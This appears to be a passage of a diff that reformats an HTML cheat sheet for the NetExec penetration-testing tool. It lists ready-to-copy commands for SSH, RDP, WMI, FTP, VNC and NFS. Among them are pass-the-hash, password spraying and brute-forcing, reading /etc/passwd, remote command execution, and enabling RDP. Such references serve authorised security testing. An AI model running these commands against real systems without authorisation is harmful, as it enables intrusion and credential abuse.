-  <tr><td class="label">nxc ssh 192.168.1.10 -u root -p 'pass' -x "cat /etc/passwd"</td><td class="desc">Read file via command</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc ssh 192.168.1.10 -u root -p 'pass' --no-output -x "command"</td><td class="desc">Execute without output</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc ssh 192.168.1.10 -u root -p 'pass' --put-file local.txt /tmp/remote.txt</td><td class="desc">Upload file</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc ssh 192.168.1.10 -u root -p 'pass' --get-file /etc/passwd ./passwd.txt</td><td class="desc">Download file</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ssh 192.168.1.10</td><td class="cmd">-u root -p 'pass' -x "id"</td><td class="desc">Execute command</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ssh 192.168.1.10</td><td class="cmd">-u root -p 'pass' -x "cat /etc/passwd"</td><td class="desc">Read file via command</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ssh 192.168.1.10</td><td class="cmd">-u root -p 'pass' --no-output -x "command"</td><td class="desc">Execute without output</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ssh 192.168.1.10</td><td class="cmd">-u root -p 'pass' --put-file local.txt /tmp/remote.txt</td><td class="desc">Upload file</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ssh 192.168.1.10</td><td class="cmd">-u root -p 'pass' --get-file /etc/passwd ./passwd.txt</td><td class="desc">Download file</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
 </table>
 
 <h2>Sudo</h2>
 <table>
-  <tr><td class="label">nxc ssh 192.168.1.10 -u user -p 'pass' --sudo-check</td><td class="desc">Check sudo privileges</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc ssh 192.168.1.10 -u user -p 'pass' --sudo-check-method sudo-stdin</td><td class="desc">Sudo check via stdin method</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc ssh 192.168.1.10 -u user -p 'pass' --sudo-check-method mkfifo</td><td class="desc">Sudo check via mkfifo method</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc ssh 192.168.1.10 -u user -p 'pass' --get-output-tries 10</td><td class="desc">Retry output retrieval attempts</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ssh 192.168.1.10</td><td class="cmd">-u user -p 'pass' --sudo-check</td><td class="desc">Check sudo privileges</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ssh 192.168.1.10</td><td class="cmd">-u user -p 'pass' --sudo-check-method sudo-stdin</td><td class="desc">Sudo check via stdin method</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ssh 192.168.1.10</td><td class="cmd">-u user -p 'pass' --sudo-check-method mkfifo</td><td class="desc">Sudo check via mkfifo method</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ssh 192.168.1.10</td><td class="cmd">-u user -p 'pass' --get-output-tries 10</td><td class="desc">Retry output retrieval attempts</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
 </table>
 
 </div><!-- /ssh -->
@@ -502,25 +503,25 @@
 
 <h2>Auth &amp; Access Check</h2>
 <table>
-  <tr><td class="label">nxc rdp 192.168.1.10 -u admin -p 'Pass'</td><td class="desc">Test RDP credentials</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc rdp 192.168.1.10 -u admin -H NTHASH</td><td class="desc">Pass-the-Hash</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc rdp 192.168.1.10 -u users.txt -p passwords.txt -d DOMAIN</td><td class="desc">Password spray</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc rdp 192.168.1.10 -u admin -p 'Pass' --local-auth</td><td class="desc">Local auth</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc rdp 192.168.1.10 -u admin -p 'Pass' --port 3390</td><td class="desc">Non-standard port</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc rdp 192.168.1.10 -u admin -p 'Pass' --rdp-timeout 10</td><td class="desc">Connection timeout</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc rdp 192.168.1.10</td><td class="cmd">-u admin -p 'Pass'</td><td class="desc">Test RDP credentials</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc rdp 192.168.1.10</td><td class="cmd">-u admin -H NTHASH</td><td class="desc">Pass-the-Hash</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc rdp 192.168.1.10</td><td class="cmd">-u users.txt -p passwords.txt -d DOMAIN</td><td class="desc">Password spray</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc rdp 192.168.1.10</td><td class="cmd">-u admin -p 'Pass' --local-auth</td><td class="desc">Local auth</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc rdp 192.168.1.10</td><td class="cmd">-u admin -p 'Pass' --port 3390</td><td class="desc">Non-standard port</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc rdp 192.168.1.10</td><td class="cmd">-u admin -p 'Pass' --rdp-timeout 10</td><td class="desc">Connection timeout</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
 </table>
 
 <h2>Command Execution</h2>
 <table>
-  <tr><td class="label">nxc rdp 192.168.1.10 -u admin -p 'Pass' -x "whoami /all"</td><td class="desc">Execute command via RDP (disconnects session)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc rdp 192.168.1.10</td><td class="cmd">-u admin -p 'Pass' -x "whoami /all"</td><td class="desc">Execute command via RDP (disconnects session)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
 </table>
 
 <h2>Screenshots</h2>
 <table>
-  <tr><td class="label">nxc rdp 192.168.1.10 -u admin -p 'Pass' --screenshot</td><td class="desc">Take screenshot of RDP session</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc rdp 192.168.1.10 -u admin -p 'Pass' --screenshot --screentime 10</td><td class="desc">Screenshot with wait time (seconds)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc rdp 192.168.1.10 -u admin -p 'Pass' --screenshot --res 1920x1080</td><td class="desc">Screenshot at specific resolution</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc rdp 192.168.1.10 -u admin -p 'Pass' --nla-screenshot</td><td class="desc">Screenshot when NLA is disabled</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc rdp 192.168.1.10</td><td class="cmd">-u admin -p 'Pass' --screenshot</td><td class="desc">Take screenshot of RDP session</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc rdp 192.168.1.10</td><td class="cmd">-u admin -p 'Pass' --screenshot --screentime 10</td><td class="desc">Screenshot with wait time (seconds)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc rdp 192.168.1.10</td><td class="cmd">-u admin -p 'Pass' --screenshot --res 1920x1080</td><td class="desc">Screenshot at specific resolution</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc rdp 192.168.1.10</td><td class="cmd">-u admin -p 'Pass' --nla-screenshot</td><td class="desc">Screenshot when NLA is disabled</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
 </table>
 
 </div><!-- /rdp -->
@@ -533,33 +534,33 @@
 
 <h2>Auth &amp; Queries</h2>
 <table>
-  <tr><td class="label">nxc wmi 192.168.1.10 -u admin -p 'Pass'</td><td class="desc">Test WMI access</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc wmi 192.168.1.10 -u admin -H NTHASH</td><td class="desc">Pass-the-Hash</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc wmi 192.168.1.10 -u admin -p 'Pass' -d DOMAIN</td><td class="desc">Domain auth</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc wmi 192.168.1.10 -u admin -p 'Pass' --local-auth</td><td class="desc">Local auth</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc wmi 192.168.1.10 -u admin -p 'Pass' --wmi "SELECT * FROM Win32_Process"</td><td class="desc">WMI query</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc wmi 192.168.1.10 -u admin -p 'Pass' --wmi "SELECT * FROM Win32_ComputerSystem" --wmi-namespace "root\cimv2"</td><td class="desc">WMI query with custom namespace</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc wmi 192.168.1.10 -u admin -p 'Pass' --rpc-timeout 5</td><td class="desc">RPC connection timeout</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc wmi 192.168.1.10</td><td class="cmd">-u admin -p 'Pass'</td><td class="desc">Test WMI access</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc wmi 192.168.1.10</td><td class="cmd">-u admin -H NTHASH</td><td class="desc">Pass-the-Hash</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc wmi 192.168.1.10</td><td class="cmd">-u admin -p 'Pass' -d DOMAIN</td><td class="desc">Domain auth</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc wmi 192.168.1.10</td><td class="cmd">-u admin -p 'Pass' --local-auth</td><td class="desc">Local auth</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc wmi 192.168.1.10</td><td class="cmd">-u admin -p 'Pass' --wmi "SELECT * FROM Win32_Process"</td><td class="desc">WMI query</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc wmi 192.168.1.10</td><td class="cmd">-u admin -p 'Pass' --wmi "SELECT * FROM Win32_ComputerSystem" --wmi-namespace "root\cimv2"</td><td class="desc">WMI query with custom namespace</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc wmi 192.168.1.10</td><td class="cmd">-u admin -p 'Pass' --rpc-timeout 5</td><td class="desc">RPC connection timeout</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
 </table>
 
 <h2>Command Execution</h2>
 <table>
-  <tr><td class="label">nxc wmi 192.168.1.10 -u admin -p 'Pass' -x "whoami"</td><td class="desc">Execute command via WMI</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc wmi 192.168.1.10 -u admin -p 'Pass' --exec-method wmiexec -x "whoami"</td><td class="desc">Force wmiexec method</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc wmi 192.168.1.10 -u admin -p 'Pass' --exec-method wmiexec-event -x "whoami"</td><td class="desc">WMI event-based execution (stealthier)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc wmi 192.168.1.10 -u admin -p 'Pass' --exec-timeout 10</td><td class="desc">Execution timeout</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc wmi 192.168.1.10 -u admin -p 'Pass' --no-output -x "command"</td><td class="desc">Execute without output</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc wmi 192.168.1.10</td><td class="cmd">-u admin -p 'Pass' -x "whoami"</td><td class="desc">Execute command via WMI</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc wmi 192.168.1.10</td><td class="cmd">-u admin -p 'Pass' --exec-method wmiexec -x "whoami"</td><td class="desc">Force wmiexec method</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc wmi 192.168.1.10</td><td class="cmd">-u admin -p 'Pass' --exec-method wmiexec-event -x "whoami"</td><td class="desc">WMI event-based execution (stealthier)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc wmi 192.168.1.10</td><td class="cmd">-u admin -p 'Pass' --exec-timeout 10</td><td class="desc">Execution timeout</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc wmi 192.168.1.10</td><td class="cmd">-u admin -p 'Pass' --no-output -x "command"</td><td class="desc">Execute without output</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
 </table>
 
 <h2>WMI Modules</h2>
 <table>
-  <tr><td class="label">nxc wmi 192.168.1.10 -u user -p pass -M ioxidresolver</td><td class="desc">Discover additional interfaces via IOXIDResolver</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc wmi 192.168.1.10 -u user -p pass -M spooler</td><td class="desc">Check Print Spooler via WMI</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc wmi 192.168.1.10 -u user -p pass -M zerologon</td><td class="desc">Zerologon check via WMI</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc wmi 192.168.1.10 -u admin -p pass -M bitlocker</td><td class="desc">BitLocker status via WMI</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc wmi 192.168.1.10 -u admin -p pass -M enum_dns</td><td class="desc">Enumerate DNS records via WMI</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc wmi 192.168.1.10 -u admin -p pass -M get_netconnections</td><td class="desc">Network connections via WMI</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc wmi 192.168.1.10 -u admin -p pass -M rdp -o ACTION=enable</td><td class="desc">Enable RDP via WMI</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc wmi 192.168.1.10</td><td class="cmd">-u user -p pass -M ioxidresolver</td><td class="desc">Discover additional interfaces via IOXIDResolver</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc wmi 192.168.1.10</td><td class="cmd">-u user -p pass -M spooler</td><td class="desc">Check Print Spooler via WMI</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc wmi 192.168.1.10</td><td class="cmd">-u user -p pass -M zerologon</td><td class="desc">Zerologon check via WMI</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc wmi 192.168.1.10</td><td class="cmd">-u admin -p pass -M bitlocker</td><td class="desc">BitLocker status via WMI</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc wmi 192.168.1.10</td><td class="cmd">-u admin -p pass -M enum_dns</td><td class="desc">Enumerate DNS records via WMI</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc wmi 192.168.1.10</td><td class="cmd">-u admin -p pass -M get_netconnections</td><td class="desc">Network connections via WMI</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc wmi 192.168.1.10</td><td class="cmd">-u admin -p pass -M rdp -o ACTION=enable</td><td class="desc">Enable RDP via WMI</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
 </table>
 
 </div><!-- /wmi -->
@@ -572,15 +573,15 @@
 
 <h2>Auth &amp; File Operations</h2>
 <table>
-  <tr><td class="label">nxc ftp 192.168.1.10 -u admin -p 'pass'</td><td class="desc">FTP login test</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc ftp 192.168.1.10 -u anonymous -p ''</td><td class="desc">Anonymous FTP test</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc ftp 192.168.1.0/24 -u anonymous -p '' --ls</td><td class="desc">Find anonymous FTP access on subnet</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc ftp 192.168.1.10 -u users.txt -p passwords.txt</td><td class="desc">Brute-force FTP</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc ftp 192.168.1.10 -u admin -p 'pass' --port 2121</td><td class="desc">Non-standard port</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc ftp 192.168.1.10 -u admin -p 'pass' --ls</td><td class="desc">List root directory</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc ftp 192.168.1.10 -u admin -p 'pass' --ls /var/www</td><td class="desc">List specific directory</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc ftp 192.168.1.10 -u admin -p 'pass' --get file.txt</td><td class="desc">Download file</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc ftp 192.168.1.10 -u admin -p 'pass' --put local.txt remote.txt</td><td class="desc">Upload file</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ftp 192.168.1.10</td><td class="cmd">-u admin -p 'pass'</td><td class="desc">FTP login test</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ftp 192.168.1.10</td><td class="cmd">-u anonymous -p ''</td><td class="desc">Anonymous FTP test</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ftp 192.168.1.0/24</td><td class="cmd">-u anonymous -p '' --ls</td><td class="desc">Find anonymous FTP access on subnet</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ftp 192.168.1.10</td><td class="cmd">-u users.txt -p passwords.txt</td><td class="desc">Brute-force FTP</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ftp 192.168.1.10</td><td class="cmd">-u admin -p 'pass' --port 2121</td><td class="desc">Non-standard port</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ftp 192.168.1.10</td><td class="cmd">-u admin -p 'pass' --ls</td><td class="desc">List root directory</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ftp 192.168.1.10</td><td class="cmd">-u admin -p 'pass' --ls /var/www</td><td class="desc">List specific directory</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ftp 192.168.1.10</td><td class="cmd">-u admin -p 'pass' --get file.txt</td><td class="desc">Download file</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc ftp 192.168.1.10</td><td class="cmd">-u admin -p 'pass' --put local.txt remote.txt</td><td class="desc">Upload file</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
 </table>
 
 </div><!-- /ftp -->
@@ -593,13 +594,13 @@
 
 <h2>Auth &amp; Screenshots</h2>
 <table>
-  <tr><td class="label">nxc vnc 192.168.1.10 -u admin -p 'pass'</td><td class="desc">VNC login test</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc vnc 192.168.1.10 -u admin -p passwords.txt</td><td class="desc">Password brute-force</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc vnc 192.168.1.0/24 -u admin -p 'pass'</td><td class="desc">Subnet spray</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc vnc 192.168.1.10 -u admin -p 'pass' --port 5901</td><td class="desc">Non-standard port</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc vnc 192.168.1.10 -u admin -p 'pass' --vnc-sleep 5</td><td class="desc">Add sleep between connections (rate limiting)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc vnc 192.168.1.10 -u admin -p 'pass' --screenshot</td><td class="desc">Take screenshot</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc vnc 192.168.1.10 -u admin -p 'pass' --screenshot --screentime 5</td><td class="desc">Screenshot with wait time</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc vnc 192.168.1.10</td><td class="cmd">-u admin -p 'pass'</td><td class="desc">VNC login test</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc vnc 192.168.1.10</td><td class="cmd">-u admin -p passwords.txt</td><td class="desc">Password brute-force</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc vnc 192.168.1.0/24</td><td class="cmd">-u admin -p 'pass'</td><td class="desc">Subnet spray</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc vnc 192.168.1.10</td><td class="cmd">-u admin -p 'pass' --port 5901</td><td class="desc">Non-standard port</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc vnc 192.168.1.10</td><td class="cmd">-u admin -p 'pass' --vnc-sleep 5</td><td class="desc">Add sleep between connections (rate limiting)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc vnc 192.168.1.10</td><td class="cmd">-u admin -p 'pass' --screenshot</td><td class="desc">Take screenshot</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc vnc 192.168.1.10</td><td class="cmd">-u admin -p 'pass' --screenshot --screentime 5</td><td class="desc">Screenshot with wait time</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
 </table>
 
 </div><!-- /vnc -->
@@ -612,16 +613,16 @@
 
 <h2>Enumeration &amp; File Operations</h2>
 <table>
-  <tr><td class="label">nxc nfs 192.168.1.10</td><td class="desc">Discover NFS exports (no auth required)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc nfs 192.168.1.0/24</td><td class="desc">Scan subnet for NFS shares</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc nfs 192.168.1.10 --shares</td><td class="desc">List NFS exports</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc nfs 192.168.1.10 --enum-shares</td><td class="desc">Enumerate share contents (depth 3)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc nfs 192.168.1.10 --enum-shares 5</td><td class="desc">Enumerate share contents with custom depth</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc nfs 192.168.1.10 --port 2049 --nfs-timeout 10</td><td class="desc">Custom port and timeout</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc nfs 192.168.1.10 --share /export --ls</td><td class="desc">List root of a specific share</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc nfs 192.168.1.10 --share /export --ls /path/to/dir</td><td class="desc">List specific directory in share</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc nfs 192.168.1.10 --share /export --get-file remote.txt local.txt</td><td class="desc">Download file from NFS share</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc nfs 192.168.1.10 --share /export --put-file local.txt remote.txt</td><td class="desc">Upload file to NFS share</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc nfs 192.168.1.10</td><td class="cmd"></td><td class="desc">Discover NFS exports (no auth required)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc nfs 192.168.1.0/24</td><td class="cmd"></td><td class="desc">Scan subnet for NFS shares</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc nfs 192.168.1.10 --shares</td><td class="cmd"></td><td class="desc">List NFS exports</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc nfs 192.168.1.10 --enum-shares</td><td class="cmd"></td><td class="desc">Enumerate share contents (depth 3)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc nfs 192.168.1.10</td><td class="cmd">--enum-shares 5</td><td class="desc">Enumerate share contents with custom depth</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc nfs 192.168.1.10</td><td class="cmd">--port 2049 --nfs-timeout 10</td><td class="desc">Custom port and timeout</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc nfs 192.168.1.10</td><td class="cmd">--share /export --ls</td><td class="desc">List root of a specific share</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc nfs 192.168.1.10</td><td class="cmd">--share /export --ls /path/to/dir</td><td class="desc">List specific directory in share</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc nfs 192.168.1.10</td><td class="cmd">--share /export --get-file remote.txt local.txt</td><td class="desc">Download file from NFS share</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc nfs 192.168.1.10</td><td class="cmd">--share /export --put-file local.txt remote.txt</td><td class="desc">Upload file to NFS share</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
 </table>
 
 </div><!-- /nfs -->
@@ -634,77 +635,77 @@
 
 <h2>Global Runtime Options</h2>
 <table>
-  <tr><td class="label">nxc smb targets.txt -u user -p pass -t 256</td><td class="desc">Set number of threads (default: 256)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb targets.txt -u user -p pass --timeout 10</td><td class="desc">Connection timeout per thread (seconds)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
